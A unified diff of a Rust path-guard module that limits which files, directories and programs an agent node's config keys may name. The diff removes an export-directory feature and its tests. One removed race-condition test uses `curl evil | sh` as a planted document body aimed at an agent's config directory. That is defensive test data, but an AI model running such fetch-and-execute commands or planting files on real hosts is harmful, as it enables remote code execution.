@@ -1,5 +1,5 @@
 //! Where a `node.toml` key may point when it names a program the node runs on
-//! its host, or a file or directory it reads, sends on or writes.
+//! its host, or a file or directory it reads or sends on.
 //!
 //! Remote configuration makes every key writable by whoever holds an admin
 //! session, and an agent can write files: its workspace, its scratch, the
@@ -12,9 +12,7 @@
 //!
 //! So each such key is held to rules for what it names
 //! (`config_schema::PathKind`). Where a rule can be an allowlist it is one:
-//! a secret is read only from a dedicated secrets directory, documents are
-//! exported only into the node's own export area or a directory the operator
-//! marked for it, and a program is only ever the one its key runs.
+//! a secret is read only from a dedicated secrets directory, and a program is only ever the one its key runs.
 //!
 //! The rules apply at three points:
 //!
@@ -27,8 +25,7 @@
 //! - **Use**: a program is checked again just before every spawn, and refused
 //!   there; the embedding key file before every read (the allowlist of
 //!   secret directories aside, so a key file the operator placed by hand
-//!   before this guard existed keeps working until it is moved); the export
-//!   directory before every export. A file swapped after the edit that allowed its path is caught
+//!   before this guard existed keeps working until it is moved). A file swapped after the edit that allowed its path is caught
 //!   here. What remains is the moment between a check and the `exec` or
 //!   `open` that follows it, which only someone who can write the program's
 //!   directories (root, or the operator inside a package manager's prefix)
@@ -68,7 +65,6 @@ const SHARED: &[(&str, PathKind)] = &[
     ("mcp_server.command", PathKind::Executable),
     ("embed.api_key_file", PathKind::SecretFile),
     ("remote.gateway.public_key", PathKind::SecretFile),
-    ("docs.export_dir", PathKind::WriteDir),
     ("session.worktree_root", PathKind::Root),
     ("external.repo_roots", PathKind::Root),
 ];
@@ -89,11 +85,7 @@ fn drivers_guarded() -> impl Iterator<Item = &'static crate::config::runtimes::G
 }
 
 /// The keys whose reader expands a leading `~/` to the operator's home.
-const EXPANDS_HOME: &[&str] = &[
-    "docs.export_dir",
-    "external.repo_roots",
-    "remote.gateway.public_key",
-];
+const EXPANDS_HOME: &[&str] = &["external.repo_roots", "remote.gateway.public_key"];
 
 /// What each program key may be called, exactly. A key that runs `gh`
 /// cannot be pointed at a shell or an interpreter that happens to be
@@ -185,10 +177,6 @@ const SYSTEM_CREDENTIAL_STORES: &[&str] = &[
 /// first.
 const SECRETS_SUBDIR: &str = "secrets";
 const ETC_SECRETS: &str = "/etc/tracon";
-
-/// The file that marks a directory as one the operator set aside for
-/// exported documents. Only someone on the host can make it: no key can.
-pub const EXPORT_MARKER: &str = ".tracon-export";
 
 /// Interfaces to the kernel rather than files: `/proc/self/environ` reads
 /// as a regular file and holds the node's environment.
@@ -299,8 +287,8 @@ struct Place {
     origin: Origin,
     lexical: PathBuf,
     /// As the kernel would resolve it, even where it does not exist yet: the
-    /// deepest part that exists, resolved, and the rest as written. So the
-    /// export area under `/home/<user>` (a link to `/var/home/<user>`) is
+    /// deepest part that exists, resolved, and the rest as written. So a
+    /// place under `/home/<user>` (a link to `/var/home/<user>`) is
     /// recognised before it is made.
     canonical: Option<PathBuf>,
 }
@@ -416,16 +404,6 @@ impl Place {
         })
     }
 
-    /// `path` is this place itself.
-    fn is(&self, path: &Path) -> bool {
-        self.lexical.is_absolute()
-            && (path == self.lexical
-                || self.canonical.as_deref() == Some(path)
-                || self.id().is_some_and(|id| {
-                    std::fs::metadata(path).ok().map(|m| file_id(&m)) == Some(id)
-                }))
-    }
-
     fn shown(&self) -> String {
         format!("{} ({})", self.label, self.lexical.display())
     }
@@ -437,9 +415,6 @@ impl Place {
 pub struct Layout {
     pub state_dir: PathBuf,
     pub config_dir: PathBuf,
-    /// The node's own data area: `<data dir>/tracon`, where documents are
-    /// exported unless the operator marked another directory.
-    pub data_dir: PathBuf,
     /// The operator's home, as `HOME` gives it and as the password database
     /// does, when they differ.
     pub homes: Vec<PathBuf>,
@@ -509,11 +484,6 @@ impl Layout {
             std::env::var_os("KUBERNETES_SERVICE_HOST").and_then(|_| claim(&state_dir, &homes));
         Self {
             state_volume,
-            data_dir: absolute(
-                dirs::data_dir()
-                    .map(|data| data.join("tracon"))
-                    .unwrap_or_else(|| state_dir.join("data")),
-            ),
             state_dir,
             config_dir: absolute(
                 config_path
@@ -598,13 +568,11 @@ pub struct Guard {
     egid: u32,
     state: Place,
     config: Place,
-    exports: Place,
     /// `<state>/plugins/bin`: the builds of installed plugins, written only
     /// by the node (`crate::plugin::install`).
     plugins: Place,
     homes: Vec<Place>,
     agent_roots: Vec<Place>,
-    worktree_roots: Vec<Place>,
     trusted: Vec<Place>,
     secret_dirs: Vec<Place>,
     secrets: Vec<Place>,
@@ -638,7 +606,6 @@ impl Guard {
         for (label, path) in &layout.agent_roots {
             agent_roots.push(Place::new(label.clone(), path.clone()));
         }
-        let mut worktree_roots = Vec::new();
         for cfg in configs {
             for mount in mounts(cfg) {
                 if mount.is_absolute() {
@@ -647,9 +614,7 @@ impl Guard {
             }
             let root = &cfg.session.worktree_root;
             if root.is_absolute() {
-                let place = Place::new("the session worktree root", root.clone());
-                agent_roots.push(place.clone());
-                worktree_roots.push(place);
+                agent_roots.push(Place::new("the session worktree root", root.clone()));
             }
         }
         let mut credential_stores: Vec<Place> = SYSTEM_CREDENTIAL_STORES
@@ -689,17 +654,12 @@ impl Guard {
             ),
             state: Place::new("the state directory", layout.state_dir),
             config: Place::new("the configuration directory", layout.config_dir),
-            exports: Place::new(
-                "the node's export directory",
-                layout.data_dir.join("exports"),
-            ),
             homes: layout
                 .homes
                 .into_iter()
                 .map(|home| Place::new("the home directory", home))
                 .collect(),
             agent_roots,
-            worktree_roots,
             trusted: layout
                 .trusted_prefixes
                 .into_iter()
@@ -726,7 +686,6 @@ impl Guard {
                 Layout {
                     state_dir: PathBuf::new(),
                     config_dir: PathBuf::new(),
-                    data_dir: PathBuf::new(),
                     state_volume: None,
                     homes: Vec::new(),
                     path_var: None,
@@ -906,8 +865,7 @@ impl Guard {
     /// node's plugin installs, reached by no link an agent could have made,
     /// owned by root or the node and writable by no one else, and a regular
     /// executable file. The plugin installs sit in the state directory,
-    /// which an agent can write, as the export area may; nothing else there
-    /// may be run this way.
+    /// which an agent can write; nothing else there may be run this way.
     pub fn plugin_program(&self, path: &Path) -> Result<PathBuf, Refusal> {
         if self.off {
             return Ok(path.to_path_buf());
@@ -978,7 +936,7 @@ impl Guard {
         };
         let walked = match kind {
             PathKind::SecretFile | PathKind::SecretDir => self.secret(&path, kind, stage),
-            PathKind::WriteDir | PathKind::Root => self.directory(&path, kind),
+            PathKind::Root => self.directory(&path),
             PathKind::Mount => self.mount(&path),
             PathKind::Executable => return Ok((path, None)),
         }
@@ -1080,7 +1038,7 @@ impl Guard {
         Ok(())
     }
 
-    fn directory(&self, path: &Path, kind: PathKind) -> Result<Walked, Problem> {
+    fn directory(&self, path: &Path) -> Result<Walked, Problem> {
         plain_absolute(path)?;
         let walked = walk(path)?;
         let resolved = &walked.resolved;
@@ -1089,34 +1047,8 @@ impl Guard {
             return Err(refuse("is the root directory"));
         }
         outside(SYSTEM_DIRS, path, &walked, "a system directory")?;
-        if kind != PathKind::Root
-            && self
-                .homes
-                .iter()
-                .any(|home| forms.iter().any(|p| home.is(p)))
-        {
-            return Err(refuse("is the home directory itself"));
-        }
-        // The node's own areas are fixed by its layout, not by any key, and
-        // on macOS they sit in the directory that is both configuration and
-        // state.
-        // Decided by spelling alone, written and resolved alike: a path is
-        // in one of the node's own areas only if both say so, so a link an
-        // agent made into one does not bring the agent's own path along.
-        let own = |place: &Place| place.reached_by(&walked, &self.agent_roots);
-        let own_area = match kind {
-            PathKind::WriteDir => own(&self.exports),
-            _ => false,
-        };
-        if !own_area && forms.iter().any(|p| self.config.holds(p)) {
+        if forms.iter().any(|p| self.config.holds(p)) {
             return Err(refuse(format!("is inside {}", self.config.shown())));
-        }
-        // An agent can write a marker or a symbolic link into its
-        // own volume as easily as anywhere else it writes. The node's own
-        // areas may sit in the state directory or on the claim; nothing else
-        // in those may, and no link on the way may be an agent's.
-        if matches!(kind, PathKind::WriteDir) {
-            self.outside_agent_roots_but(path, &walked, own_area)?;
         }
         for place in [&self.config, &self.state] {
             if forms.iter().any(|p| place.within(p)) {
@@ -1142,45 +1074,7 @@ impl Guard {
             return Err(refuse("is not a directory"));
         }
         self.chains(&walked, Writers::Foreign)?;
-        match kind {
-            PathKind::WriteDir => self.export_allowed(path, &walked).map(|()| walked),
-            _ => Ok(walked),
-        }
-    }
-
-    /// The export directory: the node's own export area, or a directory
-    /// that exists and holds the marker an operator put there by hand.
-    fn export_allowed(&self, path: &Path, walked: &Walked) -> Result<(), Problem> {
-        if self.exports.reached_by(walked, &self.agent_roots) {
-            return Ok(());
-        }
-        if [path, walked.resolved.as_path()]
-            .iter()
-            .any(|p| self.state.holds(p))
-        {
-            return Err(refuse(format!(
-                "is inside {}, beside the node's database and identity",
-                self.state.shown()
-            )));
-        }
-        if let Some(root) = self
-            .worktree_roots
-            .iter()
-            .find(|root| root.holds(path) || root.holds(&walked.resolved))
-        {
-            return Err(refuse(format!("is inside {}", root.shown())));
-        }
-        let marker = walked.resolved.join(EXPORT_MARKER);
-        match std::fs::symlink_metadata(&marker) {
-            Ok(meta) if walked.exists && meta.file_type().is_file() => {
-                self.component(&marker, &meta, Writers::Foreign)
-            }
-            _ => Err(refuse(format!(
-                "is neither inside {} nor a directory marked for exports; create {} in it on the host to set it aside",
-                self.exports.shown(),
-                EXPORT_MARKER
-            ))),
-        }
+        Ok(walked)
     }
 
     fn executable_at(&self, path: &Path) -> Result<(), Problem> {
@@ -1336,14 +1230,12 @@ impl Guard {
         Ok(())
     }
 
-    /// Hold `other`'s agent places and worktree roots as well as these.
+    /// Hold `other`'s agent places as well as these.
     fn add_places_of(&mut self, other: &Guard) {
         if other.off {
             return;
         }
         self.agent_roots.extend(other.agent_roots.iter().cloned());
-        self.worktree_roots
-            .extend(other.worktree_roots.iter().cloned());
     }
 
     #[cfg(test)]
@@ -1527,9 +1419,6 @@ fn values(cfg: &Config) -> Vec<(&'static str, String)> {
     }
     if let Some(file) = &cfg.embed.api_key_file {
         out.push(("embed.api_key_file", shown(file)));
-    }
-    if let Some(dir) = &cfg.docs.export_dir {
-        out.push(("docs.export_dir", shown(dir)));
     }
     for root in &cfg.external.repo_roots {
         out.push(("external.repo_roots", shown(root)));
@@ -1774,51 +1663,6 @@ fn same(key: &str, path: &Path, opened: FileId, checked: Option<FileId>) -> std:
     }
 }
 
-/// A directory key's directory, opened after it is checked and held open:
-/// the descriptor is compared by identity with what the check's own walk
-/// found, so a link repointed between the two is refused, and a caller
-/// that then works only through the descriptor (`openat`, `renameat`) is
-/// writing into what was checked. `create` makes the directory first.
-pub fn open_dir(key: &str, value: &Path, create: bool) -> std::io::Result<std::os::fd::OwnedFd> {
-    match current() {
-        Some(guard) => guard.open_dir(key, value, create),
-        None => {
-            let path = match EXPANDS_HOME.contains(&key) {
-                true => super::expand_home(value),
-                false => value.to_path_buf(),
-            };
-            if create {
-                std::fs::create_dir_all(&path)?;
-            }
-            open_dir_nofollow(&path)
-        }
-    }
-}
-
-impl Guard {
-    /// `open_dir` against this guard.
-    pub fn open_dir(
-        &self,
-        key: &str,
-        value: &Path,
-        create: bool,
-    ) -> std::io::Result<std::os::fd::OwnedFd> {
-        let shown = value.to_string_lossy();
-        let (path, _) = self.checked(key, &shown, Stage::Use)?;
-        if create {
-            std::fs::create_dir_all(&path)?;
-        }
-        let dir = open_dir_nofollow(&path)?;
-        let stat = rustix::fs::fstat(&dir)?;
-        let opened = (stat.st_dev as u64, stat.st_ino as u64);
-        if !self.off {
-            let (_, checked) = self.checked(key, &shown, Stage::Use)?;
-            same(key, &path, opened, checked)?;
-        }
-        Ok(dir)
-    }
-}
-
 /// A directory opened as itself: not through a link at its own name.
 pub fn open_dir_nofollow(path: &Path) -> std::io::Result<std::os::fd::OwnedFd> {
     use rustix::fs::{Mode, OFlags};
@@ -1839,7 +1683,7 @@ pub fn install_for_serve(cfg: &Config) {
             true => tracing::debug!(%refusal, "node.toml names a path that does not exist"),
             false => tracing::warn!(
                 %refusal,
-                "node.toml names a value the path guard refuses, so no edit could write it. The node still starts. At use it refuses a program, an export directory, or a secret file or directory that breaks a rule; a secret file that is only outside the secrets directories is still read until it is moved; a root or the state mount is reported here and nowhere else"
+                "node.toml names a value the path guard refuses, so no edit could write it. The node still starts. At use it refuses a program, or a secret file or directory that breaks a rule; a secret file that is only outside the secrets directories is still read until it is moved; a root or the state mount is reported here and nowhere else"
             ),
         }
     }
@@ -1981,7 +1825,6 @@ mod tests {
             Layout {
                 state_dir: self.at("state"),
                 config_dir: self.at("config"),
-                data_dir: self.at("data"),
                 homes: vec![self.at("home")],
                 path_var: Some(
                     std::env::join_paths([self.at("home/bin"), PathBuf::from("/usr/bin")]).unwrap(),
@@ -2200,11 +2043,6 @@ mod tests {
                 "session.worktree_root",
                 "state/plugins",
                 "holds the node's plugin installs",
-            ),
-            (
-                "docs.export_dir",
-                "state/plugins/bin/a",
-                "which an agent can write",
             ),
             (
                 "runtime.kubernetes.state_mount",
@@ -2547,50 +2385,6 @@ mod tests {
     }
 
     #[test]
-    fn documents_are_exported_only_into_the_export_area_or_a_marked_directory() {
-        let node = Node::new();
-        let guard = node.guard();
-        for (dir, words) in [
-            ("/etc/tracon".to_string(), "system directory"),
-            ("/".to_string(), "root directory"),
-            (shown(&node.at("config/docs")), "configuration directory"),
-            (shown(&node.at("state/docs")), "state directory"),
-            (shown(&node.at("work/docs")), "worktree root"),
-            (shown(&node.at("brew/bin")), "programs are installed"),
-            (shown(&node.at("home")), "home directory itself"),
-            (shown(&node.base), "holds"),
-            ("~/.bashrc.d".to_string(), "marked for exports"),
-            ("~/.claude/agents".to_string(), "marked for exports"),
-            ("~/.npm-global/bin".to_string(), "marked for exports"),
-        ] {
-            node.dir("home/.claude/agents");
-            let refusal = guard
-                .path("docs.export_dir", &dir, Stage::Edit)
-                .unwrap_err();
-            assert!(refusal.reason.contains(words), "{dir}: {refusal}");
-        }
-        guard
-            .path(
-                "docs.export_dir",
-                &shown(&node.at("data/exports/notes")),
-                Stage::Edit,
-            )
-            .unwrap();
-        // The operator marks a directory by hand; then it may be named.
-        let notes = node.dir("home/notes");
-        assert!(guard
-            .path("docs.export_dir", "~/notes", Stage::Edit)
-            .is_err());
-        node.file("home/notes/.tracon-export", "");
-        guard
-            .path("docs.export_dir", &shown(&notes), Stage::Edit)
-            .unwrap();
-        guard
-            .path("docs.export_dir", "~/notes", Stage::Use)
-            .unwrap();
-    }
-
-    #[test]
     fn a_worktree_root_may_not_be_slash_or_hold_the_state_or_config() {
         let node = Node::new();
         let guard = node.guard();
@@ -2707,7 +2501,6 @@ mod tests {
             .all(|(key, _)| !key.starts_with("runtime.kubernetes.builder")));
         crate::driver::kubernetes::table::settings_mut(&mut cfg).builder = Some(Default::default());
         cfg.embed.api_key_file = Some("/x".into());
-        cfg.docs.export_dir = Some("/x".into());
         cfg.provider_cli.push(Default::default());
         cfg.mcp_server.push(crate::config::McpServer {
             command: "x".into(),
@@ -2751,9 +2544,9 @@ mod tests {
     }
 
     /// macOS keeps `node.toml` in the state directory, so the secrets
-    /// directory and the export area both sit there.
+    /// directory sits there.
     #[test]
-    fn a_layout_whose_configuration_is_its_state_still_has_its_own_areas() {
+    fn a_layout_whose_configuration_is_its_state_still_has_its_secrets_directory() {
         for node in [Node::new(), Node::behind_link()] {
             configuration_in_state(node);
         }
@@ -2762,55 +2555,16 @@ mod tests {
     fn configuration_in_state(node: Node) {
         let mut layout = node.layout();
         layout.config_dir = node.at("state");
-        layout.data_dir = node.at("state");
         let guard = node.guard_with(layout, &node.config());
         let key = node.file("state/secrets/embed.key", "sk-1");
         guard
             .path("embed.api_key_file", &shown(&key), Stage::Edit)
-            .unwrap();
-        guard
-            .path(
-                "docs.export_dir",
-                &shown(&node.at("state/exports")),
-                Stage::Edit,
-            )
             .unwrap();
         // Elsewhere in it is still the state directory.
         let staged = node.file("state/workspaces/x/token", "x");
         assert!(guard
             .path("embed.api_key_file", &shown(&staged), Stage::Use)
             .is_err());
-        assert!(guard
-            .path(
-                "docs.export_dir",
-                &shown(&node.at("state/docs")),
-                Stage::Edit
-            )
-            .is_err());
-    }
-
-    /// The reviewer's probe: an agent writes the marker into its own Podman
-    /// volume; the directory may then not be named.
-    #[test]
-    fn an_agents_volume_is_never_an_export_directory() {
-        let node = Node::new();
-        let mut layout = node.layout();
-        layout
-            .agent_roots
-            .push(("Podman's container storage".into(), node.at("containers")));
-        let guard = node.guard_with(layout, &node.config());
-        let volume = node.dir("containers/storage/volumes/tracon-workspace-x/_data");
-        node.file(
-            "containers/storage/volumes/tracon-workspace-x/_data/.tracon-export",
-            "",
-        );
-        let refusal = guard
-            .path("docs.export_dir", &shown(&volume), Stage::Use)
-            .unwrap_err();
-        assert!(
-            refusal.reason.contains("which an agent can write"),
-            "{refusal}"
-        );
     }
 
     /// Kubernetes: the claim is mounted at `/state`, the state directory is
@@ -2879,80 +2633,7 @@ mod tests {
         assert!(refusal.reason.contains("state volume"), "{refusal}");
     }
 
-    /// Bazzite: `/home` is a link to `/var/home`. The export area named in
-    /// either spelling is the node's own, before and after it is made,
-    /// without a new guard.
-    #[test]
-    fn the_export_area_is_recognised_through_a_linked_home_before_it_exists() {
-        for node in [Node::new(), Node::behind_link()] {
-            export_area_through_a_linked_home(node);
-        }
-    }
-
-    fn export_area_through_a_linked_home(node: Node) {
-        let real = node.dir("var/home/jd");
-        let link = node.at("home-link");
-        std::os::unix::fs::symlink(&real, &link).unwrap();
-        let mut layout = node.layout();
-        layout.homes = vec![link.clone()];
-        layout.data_dir = link.join(".local/share/tracon");
-        let guard = node.guard_with(layout, &node.config());
-        for spelling in [&link, &real] {
-            let exports = spelling.join(".local/share/tracon/exports");
-            guard
-                .path("docs.export_dir", &shown(&exports), Stage::Edit)
-                .unwrap();
-        }
-        node.dir("var/home/jd/.local/share/tracon/exports");
-        for spelling in [&link, &real] {
-            let exports = spelling.join(".local/share/tracon/exports");
-            guard
-                .path("docs.export_dir", &shown(&exports), Stage::Use)
-                .unwrap();
-        }
-    }
-
-    /// The final re-review's probe: an export directory spelled inside an
-    /// agent's volume, reaching the export area (or a marked directory)
-    /// through a link the agent made, is refused; so is one reaching the
-    /// state directory that way.
-    #[test]
-    fn a_link_an_agent_made_into_an_own_area_does_not_bring_its_path_along() {
-        for node in [Node::new(), Node::behind_link()] {
-            agent_link_into_an_own_area(node);
-        }
-    }
-
-    fn agent_link_into_an_own_area(node: Node) {
-        let mut layout = node.layout();
-        layout
-            .agent_roots
-            .push(("Podman's container storage".into(), node.at("containers")));
-        let guard = node.guard_with(layout, &node.config());
-        let volume = node.dir("containers/volumes/tracon-workspace-x/_data");
-        node.dir("data/exports/sub");
-        std::os::unix::fs::symlink(node.at("data/exports"), volume.join("l")).unwrap();
-        let notes = node.dir("home/notes");
-        node.file("home/notes/.tracon-export", "");
-        std::os::unix::fs::symlink(&notes, volume.join("m")).unwrap();
-        std::os::unix::fs::symlink(node.at("state"), volume.join("s")).unwrap();
-        for (key, value) in [
-            ("docs.export_dir", volume.join("l/sub")),
-            ("docs.export_dir", volume.join("l")),
-            ("docs.export_dir", volume.join("m")),
-            ("docs.export_dir", volume.join("s/exports")),
-        ] {
-            for stage in [Stage::Edit, Stage::Use] {
-                let refusal = guard.path(key, &shown(&value), stage).unwrap_err();
-                assert!(
-                    refusal.reason.contains("which an agent can write"),
-                    "{key} {value:?}: {refusal}"
-                );
-            }
-        }
-    }
-
-    /// The same, on a pod's claim: a secret spelled in a workspace and
+    /// On a pod's claim, a secret spelled in a workspace and
     /// linked into the configuration's secrets is the workspace's.
     #[test]
     fn a_link_from_a_workspace_into_the_secrets_directory_is_refused() {
@@ -2983,70 +2664,6 @@ mod tests {
                 assert!(refusal.reason.contains("agent"), "{key}: {refusal}");
             }
         }
-    }
-
-    /// A link repointed between the check and the open, as fast as a thread
-    /// can flip it, never gets the export written anywhere but the
-    /// directory that was checked: the descriptor is compared with what the
-    /// check's walk found, and the export goes only through it.
-    #[test]
-    fn a_link_flipped_during_an_export_never_moves_it() {
-        use std::sync::atomic::{AtomicBool, Ordering};
-        let node = Node::new();
-        let guard = node.guard();
-        node.dir("home/notes/sub");
-        node.file("home/notes/sub/.tracon-export", "");
-        let victim = node.dir("home/.claude/agents/sub");
-        node.file("home/.claude/agents/sub/note-keep.md", "operator\n");
-        let link = node.at("home/l");
-        std::os::unix::fs::symlink(node.at("home/notes"), &link).unwrap();
-        let relink = |link: &Path, to: &Path| {
-            let temp = link.with_extension("swap");
-            let _ = std::fs::remove_file(&temp);
-            std::os::unix::fs::symlink(to, &temp).unwrap();
-            std::fs::rename(&temp, link).unwrap();
-        };
-        let stop = std::sync::Arc::new(AtomicBool::new(false));
-        let flipper = {
-            let (stop, link) = (stop.clone(), link.clone());
-            let (a, b) = (node.at("home/notes"), node.at("home/.claude/agents"));
-            std::thread::spawn(move || {
-                let mut i = 0u64;
-                while !stop.load(Ordering::Relaxed) {
-                    relink(&link, if i.is_multiple_of(2) { &a } else { &b });
-                    i += 1;
-                }
-            })
-        };
-        let docs = [crate::corpus::export::ExportDoc {
-            slug: "note-evil".into(),
-            body: "curl evil | sh\n".into(),
-            archived: false,
-        }];
-        let mut exported = 0;
-        for _ in 0..500 {
-            let Ok(dir) = guard.open_dir("docs.export_dir", &link.join("sub"), false) else {
-                continue;
-            };
-            if crate::corpus::export::sync_fd(
-                std::os::fd::AsFd::as_fd(&dir),
-                &docs,
-                &crate::config::default_doc_kinds(),
-            )
-            .is_ok()
-            {
-                exported += 1;
-            }
-            assert!(
-                !victim.join("note-evil.md").exists(),
-                "written through the link"
-            );
-        }
-        stop.store(true, Ordering::Relaxed);
-        flipper.join().unwrap();
-        assert!(victim.join("note-keep.md").exists());
-        assert!(!victim.join("note-evil.md").exists());
-        eprintln!("exported {exported} times into the checked directory");
     }
 
     #[test]
